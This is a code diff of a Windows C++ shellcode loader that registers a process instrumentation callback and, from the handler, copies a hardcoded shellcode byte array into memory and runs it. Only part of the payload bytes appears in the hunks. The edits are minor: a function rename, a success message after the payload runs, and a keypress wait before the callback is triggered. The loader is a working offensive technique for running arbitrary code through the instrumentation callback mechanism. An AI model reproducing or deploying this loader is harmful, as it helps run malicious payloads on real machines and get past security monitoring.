@@ -9,7 +9,7 @@
 #include <winnt.h>
 #include <cstdint>
 
-#pragma comment(linker, "/INCLUDE:CallBackHandler")
+#pragma comment(linker, "/INCLUDE:CallbackHandler")
 
 
 // resolve func and it sets info for the specific process
@@ -30,7 +30,7 @@ typedef struct _PROCESS_INSTRUMENTATION_CALLBACK_INFORMATION {
 
 
 extern "C" void InstrumentationBridge();
-extern "C" void CallBackHandler(uintptr_t retAddr, uintptr_t Status);
+extern "C" void CallbackHandler(uintptr_t retAddr, uintptr_t Status);
 
 // avoid infinite recursion, using local thread - payload and what asm calls
 thread_local bool CallBack_g = false;
@@ -64,15 +64,17 @@ unsigned char buf[] =
 "\x06\x7c\x0a\x80\xfb\xe0\x75\x05\xbb\x06\xdd\x75\x76\x6a"
 "\x00\x59\x41\x89\xda\xff\xd5";
 
-extern "C" void CallBackHandler(uintptr_t retAddr, uintptr_t Status) {
+
+extern "C" void CallbackHandler(uintptr_t retAddr, uintptr_t Status) {
 
 	if (CallBack_g == true) {
 		return;
 	}
 	// mark that we are handling the callback
 	CallBack_g = true;
+
+	
 	// only once
-	static bool bFired = false;
 	if (!g_ThreadExecuted) {
 		g_ThreadExecuted = true;
 
@@ -80,6 +82,7 @@ extern "C" void CallBackHandler(uintptr_t retAddr, uintptr_t Status) {
 		if (pShellcode) {
 			memcpy(pShellcode, buf, sizeof(buf));
 			((void(*)())pShellcode)();
+			printf("[+] payload returned successfully \n");
 		}
 	}
 
@@ -178,7 +181,7 @@ int main() {
 
 	printf("[+] callback registered successfully \n");
 	printf("[#] Press <Enter> to trigger callback ...\n");
-
+	(void)getchar();
 
 	Sleep(100);
 
